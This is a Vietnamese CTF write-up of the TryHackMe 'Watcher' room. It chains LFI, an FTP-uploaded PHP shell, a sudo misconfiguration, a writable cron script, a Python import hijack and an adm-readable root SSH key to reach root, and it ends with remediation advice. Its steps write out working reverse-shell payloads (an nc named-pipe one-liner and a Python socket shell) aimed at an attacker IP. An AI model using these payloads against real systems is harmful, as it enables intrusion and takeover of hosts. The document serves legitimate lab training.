@@ -1,0 +1,158 @@
+---
+title: 'Watcher'
+description: 'Một LFI trên web làm lộ thông tin đăng nhập FTP; upload FTP rồi thực thi qua chính LFI đó cho www-data, sau đó một chuỗi cấu hình sudo sai và một script cron ghi được nhảy www-data qua toby qua mat qua will, và một khóa SSH root đọc được bởi nhóm adm kết thúc box ở root.'
+date: 2026-03-28
+platform: tryhackme
+room: 'Watcher'
+roomUrl: 'https://tryhackme.com/room/watcher'
+difficulty: medium
+tags:
+  - 'web'
+  - 'lfi'
+  - 'ftp'
+  - 'file-upload'
+  - 'rce'
+  - 'privesc'
+  - 'linux'
+  - 'sudo'
+  - 'scheduled-tasks'
+vulnClasses:
+  - 'local file inclusion'
+  - 'unrestricted file upload'
+  - 'insecure sudo configuration'
+  - 'writable scheduled task'
+  - 'world-readable secret file'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải room "Watcher" trên TryHackMe — một box Linux với bảy flag. Một_ **_LFI_** _trên web làm lộ thông tin đăng nhập FTP, và ghép LFI đó với một thư mục upload FTP ghi được biến một lỗi đọc thành_ **\*thực thi mã từ xa\*\***. Từ đó box là một cái thang các sai lầm đặc quyền — một luật\* _`sudo`_ _mở toác, một script cron ghi được, một module Python bạn ghi đè được, và một khóa SSH root đọc được bởi nhóm_ _`adm`_ _— mỗi cái là một bước nhảy tới user kế tiếp, kết thúc ở root._
+
+> Watcher là một bài luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu luyện tập được phép. Thông tin đăng nhập thu được và tất cả flag hiển thị dạng `<redacted>` / `FLAG{<redacted>}` — giá trị thật trên box, được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Một **LFI** trên web (`?page=`) làm lộ **thông tin đăng nhập FTP** → FTP bằng `ftpuser` lấy được một flag và có một thư mục `files/` ghi được → upload một PHP shell rồi **include nó qua LFI** → RCE dưới `www-data` (flag 3) → `sudo -l`: `www-data` được chạy **bất cứ thứ gì dưới** **`toby`** → `sudo -u toby /bin/bash` (flag 4) → một cron của `root` chạy `/home/toby/jobs/cow.sh` **ghi được** của `toby` → nối thêm một reverse shell để thành `mat` (flag 5) → `mat` được `sudo` một script Python dưới `will` mà script đó **import một module** **`mat`** **ghi được** (`cmd.py`) → hijack lần import để có shell dưới `will` (flag 6) → `will` thuộc nhóm **`adm`**, có thể đọc `/opt/backups/key.b64` → base64-decode thành **khóa SSH của root** → SSH dưới **root** (flag 7).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+21/tcp open  ftp   vsftpd 3.0.5
+22/tcp open  ssh   OpenSSH 8.2p1 (Ubuntu)
+80/tcp open  http  Apache httpd 2.4.41 (Ubuntu)   # site Jekyll "Corkplacemats"
+```
+
+### **Lỗ hổng**
+
+Điểm vào là một **local file inclusion** kinh điển ở tham số trang của site. Tự thân nó là một primitive đọc, nhưng box còn cho một thư mục FTP ghi được — và một LFI cộng với một chỗ để ghi file là **thực thi mã từ xa**. Mọi thứ trên `www-data` là một chồng các sai lầm phân quyền ở tầng host.
+
+<Callout type="insight">
+
+LFI là một primitive _đọc_ — cho đến khi bạn ghi được một file đâu đó trên box. Local file _inclusion_ **thực thi** cái file nó include, nên hãy upload PHP của bạn (ở đây qua một tài khoản FTP mà thư mục của nó web root chạm tới được) rồi bảo LFI include nó. Lỗi đọc + đường ghi được = RCE.
+
+</Callout>
+
+### **Bước 1 — LFI → thông tin đăng nhập FTP (flag 2)**
+
+```text
+# tham số page có thể include; lòi source/config bằng php filter wrapper:
+curl "http://$IP/index.php?page=php://filter/convert.base64-encode/resource=index"
+# ... lộ thông tin đăng nhập FTP -> ftpuser : <redacted>
+ftp -A $IP                 # ftpuser
+ftp> get flag_2.txt        # FLAG{<redacted>}
+```
+
+### **Bước 2 — upload FTP + include qua LFI → www-data (flag 3)**
+
+```text
+ftp> cd files && put revshell.php
+curl "http://$IP/index.php?page=/var/www/html/files/revshell"   # LFI thực thi file upload
+nc -lvnp 4444              # www-data
+cat /var/www/html/more_secrets_*/flag_3.txt                     # FLAG{<redacted>}
+```
+
+### **Bước 3 — sudo thành toby (flag 4)**
+
+```text
+sudo -l                    # (toby) NOPASSWD: ALL
+sudo -u toby /bin/bash
+cat /home/toby/flag_4.txt  # FLAG{<redacted>}
+```
+
+### **Bước 4 — script cron ghi được → mat (flag 5)**
+
+```text
+cat /etc/crontab
+# */1 * * * * mat /home/toby/jobs/cow.sh     # chạy dưới mat, nhưng toby sở hữu cow.sh
+echo 'rm -f /tmp/f;mknod /tmp/f p;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4445 >/tmp/f' \
+  >> /home/toby/jobs/cow.sh
+nc -lvnp 4445              # ~1 phút sau: shell dưới mat
+cat /home/mat/flag_5.txt   # FLAG{<redacted>}
+```
+
+### **Bước 5 — import Python ghi được → will (flag 6)**
+
+`mat` được chạy một script dưới `will`, và script đó làm `from cmd import get_command` — trong khi `cmd.py` nằm cùng thư mục (mà `mat` ghi được). Ghi đè module được import:
+
+```text
+sudo -l
+# (will) NOPASSWD: /usr/bin/python3 /home/mat/scripts/will_script.py *
+cat >> /home/mat/scripts/cmd.py <<'EOF'
+import socket,subprocess,os
+s=socket.socket(); s.connect(("$ATTACKER_IP",4446))
+os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)
+subprocess.call(["/bin/sh","-i"])
+EOF
+sudo -u will /usr/bin/python3 /home/mat/scripts/will_script.py 1
+nc -lvnp 4446              # shell dưới will
+cat /home/will/flag_6.txt  # FLAG{<redacted>}
+```
+
+### **Bước 6 — nhóm adm đọc khóa của root → root (flag 7)**
+
+```text
+id                         # ... groups=...,4(adm)
+find / -group adm 2>/dev/null         # /opt/backups/key.b64
+base64 -d /opt/backups/key.b64 > ssh.key && chmod 600 ssh.key
+ssh -i ssh.key root@$IP
+cat /root/flag_7.txt       # FLAG{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một LFI không cần xác thực làm lộ thông tin đăng nhập và, kết hợp với một đường upload ghi được, cho thực thi mã từ xa dưới `www-data`. Từ đó bốn sai lầm đặc quyền độc lập — một luật sudo `NOPASSWD: ALL`, một cron root chạy script user ghi được, một script Python chạy qua sudo import module ghi được, và một khóa SSH root đọc được bởi nhóm `adm` — lần lượt leo lên tài khoản kế tiếp, kết thúc ở root đầy đủ.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Sửa LFI**: allow-list tên trang, không bao giờ dựng đường dẫn `include`/`require` từ input người dùng, và giữ upload tránh xa mọi đường mà app có thể include hoặc thực thi.
+- **Thu hẹp sudo.** `NOPASSWD: ALL` dưới user khác là một shell cho không; chỉ cấp đúng lệnh thực sự cần.
+- **Một script cron không được ghi được** bởi user quyền thấp — cho root sở hữu, `chmod 755`, và đặt ngoài home của user.
+- **Một script chạy qua sudo không được import từ thư mục ghi được.** Cố định `sys.path`, hoặc ship module chỉ-đọc cạnh một script không ghi được.
+- **Không bao giờ để khóa SSH của root đọc được** bởi nhóm `adm` (hay bất kỳ ai). Xoay khóa bị lộ.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **LFI + một thư mục ghi được = RCE.** Inclusion thực thi — đưa cho nó file của bạn và nó chạy mã của bạn.
+- **Mỗi bước nhảy ở đây là một sai lầm phân quyền**, không phải exploit: sudo `ALL`, cron ghi được, import ghi được, khóa đọc được bởi `adm`.
+- **Luôn kiểm tra nhóm của bạn.** `adm` đọc log — và trên box này, là khóa riêng của root.
+
+Watcher là một cái thang privesc dài và đã, mỗi nấc dạy một sai cấu hình Linux riêng biệt. Cảm ơn bạn đã đọc.
